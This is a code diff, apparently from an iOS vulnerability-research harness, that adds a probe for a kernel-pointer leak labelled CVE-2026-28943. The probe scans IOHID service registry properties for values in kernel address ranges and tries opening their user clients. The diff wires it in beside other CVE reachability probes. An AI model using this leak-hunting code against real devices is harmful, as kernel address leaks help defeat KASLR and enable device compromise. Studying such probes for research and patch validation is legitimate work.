@@ -901,6 +901,102 @@ static void ave_open_preset(io_connect_t conn, const char *name,
     free(in); free(out);
 }
 
+// ===== CVE-2026-28943: IOHID getProperty kernel-pointer leak probe =====
+static void iohid_scan_props(CFTypeRef obj, const char *path, int depth);
+
+static BOOL looks_kptr(uint64_t v)
+{
+    // kernel text/data on arm64e iOS: 0xfffffff0_xxxxxxxx or 0xfffffe00_xxxxxxxx (heap)
+    return (v >= 0xfffffff000000000ULL && v < 0xffffffff00000000ULL) ||
+           (v >= 0xfffffe0000000000ULL && v < 0xfffffe8000000000ULL) ||
+           (v >= 0xfffffff800000000ULL);
+}
+
+static void iohid_scan_data(CFDataRef d, const char *path)
+{
+    CFIndex len = CFDataGetLength(d);
+    const uint8_t *b = CFDataGetBytePtr(d);
+    for (CFIndex i = 0; i + 8 <= len; i += 8) {
+        uint64_t v; memcpy(&v, b + i, 8);
+        if (looks_kptr(v))
+            printf("[i] 28943 HIT %s +%ld = 0x%llx\n", path, (long)i, v);
+    }
+}
+
+static void iohid_scan_props(CFTypeRef obj, const char *path, int depth)
+{
+    if (!obj || depth > 6) return;
+    CFTypeID t = CFGetTypeID(obj);
+    if (t == CFDataGetTypeID()) { iohid_scan_data((CFDataRef)obj, path); return; }
+    if (t == CFNumberGetTypeID()) {
+        long long v = 0;
+        if (CFNumberGetValue((CFNumberRef)obj, kCFNumberSInt64Type, &v) && looks_kptr((uint64_t)v))
+            printf("[i] 28943 HIT %s = 0x%llx\n", path, (unsigned long long)v);
+        return;
+    }
+    if (t == CFStringGetTypeID() || t == CFBooleanGetTypeID() || t == CFDateGetTypeID()) return;
+    if (t == CFDictionaryGetTypeID()) {
+        CFDictionaryRef d = (CFDictionaryRef)obj;
+        CFIndex n = CFDictionaryGetCount(d);
+        for (CFIndex i = 0; i < n; i++) {
+            const void *k, *v;
+            CFDictionaryGetValueAtIndex(d, i, &k, &v);
+            char kb[256] = {0};
+            if (CFGetTypeID(k) == CFStringGetTypeID())
+                CFStringGetCString((CFStringRef)k, kb, sizeof(kb), kCFStringEncodingUTF8);
+            char np[600]; snprintf(np, sizeof(np), "%s.%s", path, kb);
+            iohid_scan_props((CFTypeRef)v, np, depth + 1);
+        }
+        return;
+    }
+    if (t == CFArrayGetTypeID()) {
+        CFArrayRef a = (CFArrayRef)obj;
+        CFIndex n = CFArrayGetCount(a);
+        for (CFIndex i = 0; i < n && i < 64; i++) {
+            char np[600]; snprintf(np, sizeof(np), "%s[%ld]", path, (long)i);
+            iohid_scan_props(CFArrayGetValueAtIndex(a, i), np, depth + 1);
+        }
+    }
+}
+
+static void iohid_prop_probe(void)
+{
+    const char *classes[] = {"IOHIDEventService", "IOHIDInterface", "IOHIDDevice",
+                             "IOHIDEventDriver", "IOHIDPointing", "IOHIDKeyboard",
+                             "IOHIDSystem", "IOHIDParameter", "IOHIDResource",
+                             "IOHIDEventServiceUserClient", "IOHIDDeviceUserClient"};
+    for (int c = 0; c < 11; c++) {
+        io_iterator_t it = 0;
+        kern_return_t kr = IOServiceGetMatchingServices(kIOMainPortDefault,
+            IOServiceMatching(classes[c]), &it);
+        if (kr != KERN_SUCCESS) { printf("[i] 28943 %s: match kr=0x%x\n", classes[c], kr); continue; }
+        int cnt = 0;
+        io_service_t s;
+        while ((s = IOIteratorNext(it)) != IO_OBJECT_NULL && cnt < 8) {
+            cnt++;
+            CFMutableDictionaryRef props = NULL;
+            kern_return_t pkr = IORegistryEntryCreateCFProperties(s, &props, kCFAllocatorDefault, 0);
+            if (pkr == KERN_SUCCESS && props) {
+                char path[128]; snprintf(path, sizeof(path), "%s#%d", classes[c], cnt);
+                iohid_scan_props(props, path, 0);
+                CFRelease(props);
+            }
+            // also try opening userclient type 0 and type 1
+            for (uint32_t t = 0; t < 2; t++) {
+                io_connect_t conn = MACH_PORT_NULL;
+                if (IOServiceOpen(s, mach_task_self(), t, &conn) == KERN_SUCCESS && conn) {
+                    printf("[i] 28943 %s#%d uc type%u OPEN ok\n", classes[c], cnt, t);
+                    IOServiceClose(conn);
+                }
+            }
+            IOObjectRelease(s);
+        }
+        IOObjectRelease(it);
+        printf("[i] 28943 %s: %d services scanned\n", classes[c], cnt);
+    }
+    printf("[i] 28943: prop probe done\n");
+}
+
 // ===== CVE-2026-28951 reachability: mount/fs_snapshot probes =====
 // mount_common 18.7.9 fix: on MNT_UPDATE of a mount with MNT_SNAPSHOT
 // (0x40000000), force flags bits 0x200018 (NOSUID|NODEV|IGNORE_OWNERSHIP)
@@ -1128,6 +1224,7 @@ static void cmsg_leak_test(void)
     printf("[i] AVETest: ipv6 28972 sweep starting\n");
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
+        iohid_prop_probe();
         mount_probe();
         ave_raw_probes();
         ipv6_recon();
